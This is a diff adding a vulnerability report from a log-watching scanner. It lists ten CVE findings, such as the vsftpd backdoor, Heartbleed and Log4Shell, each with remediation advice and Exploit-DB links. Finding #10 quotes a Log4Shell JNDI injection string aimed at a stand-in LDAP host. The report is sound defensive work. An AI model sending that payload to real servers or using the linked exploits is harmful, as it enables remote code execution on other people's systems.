@@ -1,0 +1,159 @@
+==============================================================================
+ VulnWatch 1.0 - Live terminal log vulnerability report
+ Generated : 2026-12-04 12:13:19
+ Findings  : 10  (Critical 3, High 4, Medium 1, Low 0, Unrated 2)
+ Watched file: sample.log
+==============================================================================
+
++-[ #1 CRITICAL  CVSS 9.8 ]- CVE-2011-2523 - 2026-12-04 12:13:18
+| Title       : vsftpd 2.3.4 backdoor command execution
+| Detected by : signature
+| Source      : sample.log
+| Matched line: 21/tcp open ftp vsftpd 2.3.4
+| Details     : A trojaned vsftpd 2.3.4 source tarball (July 2011) opens a command shell on
+|               TCP/6200 when a username ending in ":)" is sent.
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2011-2523
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2011-2523
+| ExploitDB   : https://www.exploit-db.com/exploits/49757 (EDB-ID 49757)
+| EDB search  : https://www.exploit-db.com/search?cve=2011-2523
+| Remediation : Remove this build. Install vsftpd from your distribution's signed packages,
+|               verify checksums/signatures of anything built from source, and firewall FTP if
+|               it is not needed.
++---
+
++-[ #2 HIGH  CVSS 8.1 ]- CVE-2024-6387 - 2026-12-04 12:13:18
+| Title       : OpenSSH regreSSHion - sshd signal handler race condition
+| Detected by : signature
+| Source      : sample.log
+| Matched line: 22/tcp open ssh OpenSSH 9.2p1 Debian 2+deb12u2 (protocol 2.0)
+| Details     : Race condition in sshd's SIGALRM handler can allow unauthenticated remote code
+|               execution as root on glibc-based Linux (OpenSSH 8.5p1 - 9.7p1). Exploitation
+|               is hard but possible.
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2024-6387
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2024-6387
+| EDB search  : https://www.exploit-db.com/search?cve=2024-6387
+| Remediation : Upgrade to OpenSSH 9.8p1+ or your distro's patched package. Temporary
+|               mitigation: set 'LoginGraceTime 0' in sshd_config (exposes sshd to
+|               connection-exhaustion DoS) and restart sshd.
++---
+
++-[ #3 HIGH  CVSS 7.5 ]- CVE-2021-41773 - 2026-12-04 12:13:18
+| Title       : Apache httpd 2.4.49 path traversal / RCE
+| Detected by : signature
+| Source      : sample.log
+| Matched line: 80/tcp open http Apache httpd 2.4.49 ((Unix))
+| Details     : Path normalisation flaw allows reading files outside the document root and,
+|               with mod_cgi enabled, remote code execution (CVSS 9.8 in that case).
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2021-41773
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2021-41773
+| ExploitDB   : https://www.exploit-db.com/exploits/50383 (EDB-ID 50383)
+| EDB search  : https://www.exploit-db.com/search?cve=2021-41773
+| Remediation : Upgrade to Apache httpd 2.4.51 or later. Make sure 'Require all denied' is set
+|               for directories outside the web root.
++---
+
++-[ #4 MEDIUM  CVSS 6.0 ]- CVE-2007-2447 - 2026-12-04 12:13:18
+| Title       : Samba 'username map script' command injection
+| Detected by : signature
+| Source      : sample.log
+| Matched line: 139/tcp open netbios-ssn Samba smbd 3.0.20-Debian (workgroup: WORKGROUP)
+| Details     : Shell metacharacters in the username are passed to /bin/sh when 'username map
+|               script' is set, giving remote command execution.
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2007-2447
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2007-2447
+| ExploitDB   : https://www.exploit-db.com/exploits/16320 (EDB-ID 16320)
+| EDB search  : https://www.exploit-db.com/search?cve=2007-2447
+| Remediation : Upgrade Samba to 3.0.25rc3 or later and do not use 'username map script' with
+|               untrusted input.
++---
+
++-[ #5 CRITICAL  CVSS 9.8 ]- CVE-2020-1938 - 2026-12-04 12:13:18
+| Title       : Apache Tomcat Ghostcat AJP file read / inclusion
+| Detected by : signature
+| Source      : sample.log
+| Matched line: 8080/tcp open http Apache Tomcat 9.0.30
+| Details     : The AJP connector (TCP/8009) trusts request attributes, allowing arbitrary
+|               file read from the webapp tree and RCE if file upload is possible.
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2020-1938
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2020-1938
+| ExploitDB   : https://www.exploit-db.com/exploits/48143 (EDB-ID 48143)
+| EDB search  : https://www.exploit-db.com/search?cve=2020-1938
+| Remediation : Upgrade to Tomcat 9.0.31+ / 8.5.51+ / 7.0.100+. Disable the AJP connector or
+|               bind it to localhost and set a 'secret'.
++---
+
++-[ #6 HIGH  CVSS 7.5 ]- CVE-2021-41773 - 2026-12-04 12:13:18
+| Title       : Apache httpd 2.4.49 path traversal / RCE
+| Detected by : cve-reference
+| Source      : sample.log
+| Matched line: | CVE-2021-41773 7.5 https://vulners.com/cve/CVE-2021-41773
+| Details     : Path normalisation flaw allows reading files outside the document root and,
+|               with mod_cgi enabled, remote code execution (CVSS 9.8 in that case).
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2021-41773
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2021-41773
+| ExploitDB   : https://www.exploit-db.com/exploits/50383 (EDB-ID 50383)
+| EDB search  : https://www.exploit-db.com/search?cve=2021-41773
+| Remediation : Upgrade to Apache httpd 2.4.51 or later. Make sure 'Require all denied' is set
+|               for directories outside the web root.
++---
+
++-[ #7 UNRATED ]- no-CVE - 2026-12-04 12:13:18
+| Title       : Scanner reported a VULNERABLE state
+| Detected by : scanner-flag
+| Source      : sample.log
+| Matched line: | State: VULNERABLE
+| Details     : A scanner (for example an Nmap NSE script) flagged the target as vulnerable.
+|               Check the surrounding output for the exact CVE / advisory ID.
+| ExploitDB   : https://www.exploit-db.com/ (search by the product / CVE shown in the scan
+|               output)
+| Remediation : Identify the exact issue from the scanner output, then apply the vendor patch
+|               or mitigation.
++---
+
++-[ #8 UNRATED ]- CVE-2017-0143 - 2026-12-04 12:13:18
+| Title       : CVE referenced in tool output (not in local database)
+| Detected by : cve-reference
+| Source      : sample.log
+| Matched line: | IDs: CVE:CVE-2017-0143
+| Details     : No local details are available. Open the NVD link for the CVSS score, affected
+|               versions and references.
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2017-0143
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2017-0143
+| EDB search  : https://www.exploit-db.com/search?cve=2017-0143
+| Remediation : Read the NVD / vendor advisory and apply the vendor patch or documented
+|               mitigation. Confirm the affected version really is in use.
++---
+
++-[ #9 HIGH  CVSS 7.5 ]- CVE-2014-0160 - 2026-12-04 12:13:18
+| Title       : OpenSSL Heartbleed information disclosure
+| Detected by : signature
+| Source      : sample.log
+| Matched line: OpenSSL/1.0.1e
+| Details     : Missing bounds check in the TLS heartbeat extension lets a remote attacker
+|               read up to 64 KB of process memory per request (private keys, session data,
+|               credentials).
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2014-0160
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2014-0160
+| ExploitDB   : https://www.exploit-db.com/exploits/32764 (EDB-ID 32764)
+| EDB search  : https://www.exploit-db.com/search?cve=2014-0160
+| Remediation : Upgrade to OpenSSL 1.0.1g or later, then revoke and reissue TLS certificates,
+|               rotate private keys and reset credentials/sessions that may have leaked.
++---
+
++-[ #10 CRITICAL  CVSS 10.0 ]- CVE-2021-44228 - 2026-12-04 12:13:18
+| Title       : Log4Shell JNDI lookup string observed
+| Detected by : signature
+| Source      : sample.log
+| Matched line: GET / HTTP/1.1 User-Agent: ${jndi:ldap://x/a}
+| Details     : A ${jndi:...} lookup string was seen. Vulnerable Log4j 2.x (2.0-beta9 to
+|               2.14.1) resolves it and loads remote code. This indicates an attack attempt or
+|               a Log4Shell test.
+| NVD         : https://nvd.nist.gov/vuln/detail/CVE-2021-44228
+| CVE.org     : https://www.cve.org/CVERecord?id=CVE-2021-44228
+| EDB search  : https://www.exploit-db.com/search?cve=2021-44228
+| Remediation : Upgrade Log4j to 2.17.1+ (Java 8) or newer; remove JndiLookup.class if you
+|               cannot upgrade; egress-filter outbound LDAP/RMI; check for compromise.
++---
+
+Note: detections are based on banners/versions and CVE text in the logs. Distro
+back-ported patches can cause false positives - verify before reporting.
